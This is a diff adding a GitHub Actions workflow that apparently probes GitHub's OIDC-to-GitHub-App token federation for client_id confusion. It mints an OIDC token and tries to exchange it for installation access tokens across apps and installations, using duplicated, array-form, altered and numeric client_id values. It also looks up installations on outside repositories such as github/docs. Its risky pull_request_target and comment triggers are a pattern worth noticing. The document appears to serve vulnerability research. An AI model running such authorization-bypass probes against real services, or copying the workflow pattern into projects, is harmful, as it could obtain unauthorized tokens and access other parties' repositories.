@@ -1,0 +1,85 @@
+name: prt
+on:
+  pull_request_target:
+    types: [opened, synchronize, reopened]
+  issue_comment:
+    types: [created]
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  fed:
+    runs-on: ubuntu-latest
+    env:
+      CLIENT_ID: Iv23lib3tDwcu888RYtu
+      INSTALL_ID: "196563230"
+      WF_MARKER: PRT-V1
+      GH_JOB_TOKEN: ${{ github.token }}
+    steps:
+      - name: marker
+        run: |
+          echo "WF_MARKER=$WF_MARKER"
+          echo "GITHUB_REF=$GITHUB_REF GITHUB_EVENT_NAME=$GITHUB_EVENT_NAME GITHUB_REF_TYPE=$GITHUB_REF_TYPE"
+      - name: probe
+        shell: bash
+        run: |
+          #!/usr/bin/env bash
+          # OIDC -> GitHub App workload federation probe: cross-app / client_id confusion battery.
+          set -u
+          A_CID="Iv23lib3tDwcu888RYtu"      # app1 wf-fed-34959 : HAS a policy for this workflow
+          A_INST="196563230"
+          B_CID="Iv23liWMdgr1gYBAfmgL"      # app2 wf-fed-b-36046 : NO policy at all
+          B_INST="196569740"
+          OTHER_INST="188828265"            # user-owned app h1-scope-test-2e40
+          API=https://api.github.com
+
+          mint() {
+            curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
+              "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=$1" \
+              | python3 -c 'import sys,json;print(json.load(sys.stdin).get("value",""))'
+          }
+          IDT=$(mint "https://github.com/login/oauth"); echo "::add-mask::$IDT"
+          printf '%s' "$IDT" | cut -d. -f2 | python3 -c '
+          import sys,base64,json
+          s=sys.stdin.read().strip(); s+="="*(-len(s)%4)
+          d=json.loads(base64.urlsafe_b64decode(s))
+          print("CLAIMKEYS "+",".join(sorted(d)))
+          for k in ("ref","ref_type","event_name","workflow_ref","job_workflow_ref","environment","actor","repository","sub","aud","repository_visibility","ref_protected"):
+              print("CLAIM %s=%s" % (k, d.get(k, "<ABSENT>")))'
+
+          ex() { # ex LABEL QUERY INSTALL
+            local lbl="$1" q="$2" inst="$3"
+            local sc; sc=$(curl -sS -o x.json -w '%{http_code}' -X POST -H "Authorization: Bearer $IDT" \
+              -H "Accept: application/vnd.github+json" \
+              "$API/app/installations/${inst}/access_tokens?${q}")
+            local msg pfx
+            msg=$(python3 -c 'import json;d=json.load(open("x.json"));print(d.get("message") or ("OK perms="+json.dumps(d.get("permissions"))+" sel="+str(d.get("repository_selection"))))')
+            pfx=$(python3 -c 'import json;t=json.load(open("x.json")).get("token","");print(t[:4] if t else "-")')
+            if [ -n "$(python3 -c 'import json;print(json.load(open("x.json")).get("token",""))')" ]; then
+              echo "::add-mask::$(python3 -c 'import json;print(json.load(open("x.json"))["token"])')"
+            fi
+            echo "XTEST $lbl inst=$inst q=$q status=$sc prefix=$pfx msg=$msg"
+          }
+
+          ex control-app1            "client_id=$A_CID" "$A_INST"
+          ex app1cid-app2inst        "client_id=$A_CID" "$B_INST"
+          ex app2cid-app2inst        "client_id=$B_CID" "$B_INST"
+          ex app2cid-app1inst        "client_id=$B_CID" "$A_INST"
+          ex app1cid-otherinst       "client_id=$A_CID" "$OTHER_INST"
+          ex dup-A-then-B-on-B       "client_id=$A_CID&client_id=$B_CID" "$B_INST"
+          ex dup-B-then-A-on-B       "client_id=$B_CID&client_id=$A_CID" "$B_INST"
+          ex dup-A-then-B-on-A       "client_id=$A_CID&client_id=$B_CID" "$A_INST"
+          ex dup-B-then-A-on-A       "client_id=$B_CID&client_id=$A_CID" "$A_INST"
+          ex arr-A-on-B              "client_id[]=$A_CID" "$B_INST"
+          ex cid-space-A             "client_id=%20$A_CID" "$A_INST"
+          ex cid-upper-A             "client_id=$(printf '%s' "$A_CID" | tr 'a-z' 'A-Z')" "$A_INST"
+          ex cid-appid-numeric       "client_id=6362941" "$A_INST"
+
+          echo "--- lookup scope ---"
+          for R in "h1-pr0-org/wf-fed-poc" "h1-pr0-org/org-test-repo" "github/docs" "hackerone-pr0/subissue-test-bb"; do
+            sc=$(curl -sS -o l.json -w '%{http_code}' -H "Authorization: Bearer $IDT" \
+                -H "Accept: application/vnd.github+json" "$API/repos/$R/installation?client_id=$A_CID")
+            echo "LOOKUP repo=$R status=$sc id=$(python3 -c 'import json;d=json.load(open("l.json"));print(d.get("id") or d.get("message"))')"
+          done
+          echo "=== END PROBE ==="
+
